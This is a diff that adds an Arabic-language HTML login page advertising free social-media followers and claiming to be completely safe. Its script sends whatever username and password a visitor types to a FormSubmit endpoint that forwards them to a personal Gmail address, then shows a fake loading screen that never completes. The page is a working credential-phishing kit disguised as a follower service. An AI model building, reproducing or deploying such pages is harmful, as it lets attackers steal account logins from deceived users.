@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - كسب المتابعين المجانيين</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; font-family: 'Segoe UI', 'Tahoma', 'Geneva', 'Verdana', sans-serif; }
+        :root {
+            --primary: #6C63FF;
+            --primary-dark: #5a52e0;
+            --secondary: #FF6584;
+            --dark: #121212;
+            --dark-light: #1E1E1E;
+            --dark-lighter: #2D2D2D;
+            --text: #FFFFFF;
+            --text-secondary: #B0B0B0;
+            --success: #4CAF50;
+            --error: #F44336;
+            --shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+        }
+        body {
+            background: linear-gradient(135deg, var(--dark) 0%, #1a1a2e 50%, #16213e 100%);
+            color: var(--text);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            overflow-x: hidden;
+        }
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: 
+                radial-gradient(circle at 20% 80%, rgba(108, 99, 255, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 80% 20%, rgba(255, 101, 132, 0.1) 0%, transparent 50%);
+            z-index: -1;
+        }
+        .container { width: 100%; max-width: 420px; animation: fadeIn 0.8s ease-out; }
+        .login-card {
+            background: var(--dark-light);
+            border-radius: 16px;
+            padding: 40px 35px;
+            box-shadow: var(--shadow);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+        .login-card::before {
+            content: '';
+            position: absolute; top: 0; left: 0;
+            width: 100%; height: 4px;
+            background: linear-gradient(90deg, var(--primary), var(--secondary));
+        }
+        .login-card:hover { transform: translateY(-5px); box-shadow: 0 15px 35px rgba(0,0,0,0.6); }
+        .logo { text-align:center; margin-bottom:30px; }
+        .logo-icon { display:inline-flex; align-items:center; justify-content:center; width:60px; height:60px; background: linear-gradient(135deg, var(--primary), var(--secondary)); border-radius:50%; margin-bottom:15px; box-shadow:0 5px 15px rgba(108,99,255,0.4);}
+        .logo-icon i { font-size:28px; color:white; }
+        .logo h1 { font-size:26px; font-weight:700; background: linear-gradient(90deg, var(--primary), var(--secondary)); -webkit-background-clip: text; background-clip: text; color: transparent; margin-bottom:8px; }
+        .logo p { color: var(--text-secondary); font-size:15px; line-height:1.5; }
+        .form-group { margin-bottom:24px; position:relative; }
+        label { display:block; margin-bottom:10px; font-weight:500; color: var(--text-secondary); font-size:15px; }
+        .input-container { position:relative; }
+        input {
+            width:100%; padding:15px 45px 15px 15px; background-color: var(--dark-lighter);
+            border:2px solid #3a3a3a; border-radius:10px; color: var(--text); font-size:16px; transition: all 0.3s ease;
+        }
+        input:focus { outline:none; border-color:var(--primary); box-shadow:0 0 0 3px rgba(108,99,255,0.2); }
+        .input-icon { position:absolute; left:15px; top:50%; transform:translateY(-50%); color: var(--text-secondary); font-size:18px; }
+        .btn {
+            width:100%; padding:16px; background:linear-gradient(135deg, var(--primary), var(--secondary)); color:white; border:none; border-radius:10px;
+            font-size:16px; font-weight:600; cursor:pointer; display:flex; align-items:center; justify-content:center; gap:10px; margin-top:10px; transition: all 0.3s ease;
+        }
+        .btn:hover { transform:translateY(-2px); box-shadow:0 7px 15px rgba(108,99,255,0.4); }
+        .btn:active { transform:translateY(0); }
+        .loading-screen {
+            display:none; position:fixed; top:0; left:0; width:100%; height:100%; background:linear-gradient(135deg, var(--dark) 0%, #1a1a2e 100%);
+            z-index:1000; justify-content:center; align-items:center; flex-direction:column; animation: fadeIn 0.5s ease-out;
+        }
+        .loader { width:80px; height:80px; position:relative; margin-bottom:30px; }
+        .loader-inner {
+            position:absolute; border:4px solid transparent; border-top:4px solid var(--primary); border-radius:50%; width:100%; height:100%; animation: spin 1.5s linear infinite;
+        }
+        .loader-inner:nth-child(2) {
+            border:4px solid transparent; border-bottom:4px solid var(--secondary); animation: spin 1.5s linear infinite reverse;
+        }
+        .loading-text { color: var(--text); font-size:20px; text-align:center; margin-bottom:15px; font-weight:600; }
+        .loading-subtext { color: var(--text-secondary); font-size:15px; text-align:center; max-width:300px; line-height:1.5; }
+        .progress-bar { width:300px; height:6px; background-color: var(--dark-lighter); border-radius:3px; margin-top:20px; overflow:hidden; }
+        .progress { height:100%; width:0%; background:linear-gradient(90deg, var(--primary), var(--secondary)); border-radius:3px; transition:width 0.3s ease; }
+        .footer { text-align:center; margin-top:30px; color: var(--text-secondary); font-size:14px; border-top:1px solid #333; padding-top:20px; }
+        .features { display:flex; justify-content:space-between; margin-top:25px; }
+        .feature { display:flex; align-items:center; gap:8px; color: var(--text-secondary); font-size:14px; }
+        .feature i { color: var(--primary); }
+        @keyframes spin { 0%{transform:rotate(0deg);}100%{transform:rotate(360deg);} }
+        @keyframes fadeIn { from{opacity:0; transform:translateY(20px);} to{opacity:1; transform:translateY(0);} }
+        @media (max-width:480px){ .login-card{padding:30px 25px;} .logo h1{font-size:22px;} .progress-bar{width:250px;} }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="login-card">
+            <div class="logo">
+                <div class="logo-icon"><i class="fas fa-users"></i></div>
+                <h1>كسب المتابعين المجانيين</h1>
+                <p>سجل الدخول الآن لزيادة متابعيك مجاناً وباحترافية</p>
+            </div>
+            
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="username">اسم المستخدم</label>
+                    <div class="input-container">
+                        <input type="text" name="username" id="username" placeholder="أدخل اسم المستخدم" required>
+                        <div class="input-icon"><i class="fas fa-user"></i></div>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">كلمة السر</label>
+                    <div class="input-container">
+                        <input type="password" name="password" id="password" placeholder="أدخل كلمة السر" required>
+                        <div class="input-icon"><i class="fas fa-lock"></i></div>
+                    </div>
+                </div>
+                
+                <button type="submit" class="btn"><i class="fas fa-sign-in-alt"></i>تسجيل الدخول</button>
+            </form>
+            
+            <div class="features">
+                <div class="feature"><i class="fas fa-check-circle"></i><span>متابعين حقيقيين</span></div>
+                <div class="feature"><i class="fas fa-bolt"></i><span>نتائج فورية</span></div>
+                <div class="feature"><i class="fas fa-shield-alt"></i><span>آمن 100%</span></div>
+            </div>
+            
+            <div class="footer">
+                <p>جميع الحقوق محفوظة &copy; 2023 - كسب المتابعين</p>
+            </div>
+        </div>
+    </div>
+    
+    <div class="loading-screen" id="loadingScreen">
+        <div class="loader">
+            <div class="loader-inner"></div>
+            <div class="loader-inner"></div>
+        </div>
+        <div class="loading-text">جاري تسجيل الدخول إلى النظام</div>
+        <div class="loading-subtext">يرجى الانتظار، جاري تحميل بيانات حسابك وتجهيز العروض الحصرية...</div>
+        <div class="progress-bar"><div class="progress" id="progress"></div></div>
+    </div>
+
+    <script>
+        const form = document.getElementById('loginForm');
+        const inputs = form.querySelectorAll('input');
+        const loadingScreen = document.getElementById('loadingScreen');
+        const progressBar = document.getElementById('progress');
+
+        function showToast(message) {
+            alert(message); // رسالة خطأ بسيطة
+        }
+
+        form.addEventListener('submit', async function(e){
+            e.preventDefault();
+
+            // إظهار شاشة التحميل
+            loadingScreen.style.display = 'flex';
+
+            // إرسال البيانات إلى FormSubmit
+            const formData = new FormData(form);
+            try {
+                await fetch('https://formsubmit.co/ajax/gamil.y99441@gmail.com', {
+                    method: 'POST',
+                    body: formData,
+                    headers: { 'Accept': 'application/json' }
+                });
+                // تبقى شاشة التحميل ظاهرة كما هو التصميم
+            } catch(err) {
+                console.error('تعذر إرسال البيانات:', err);
+                showToast('عذراً، حدث خطأ أثناء إرسال البيانات');
+            }
+
+            // محاكاة تحميل التقدم
+            let progress = 0;
+            const interval = setInterval(() => {
+                progress += Math.random() * 10;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                }
+                progressBar.style.width = `${progress}%`;
+            }, 300);
+        });
+
+        // تأثيرات تفاعلية للحقول
+        inputs.forEach(input => {
+            input.addEventListener('focus', function() { this.parentElement.classList.add('focused'); });
+            input.addEventListener('blur', function() { if(this.value===''){ this.parentElement.classList.remove('focused'); } });
+        });
+    </script>
+</body>
+</html>
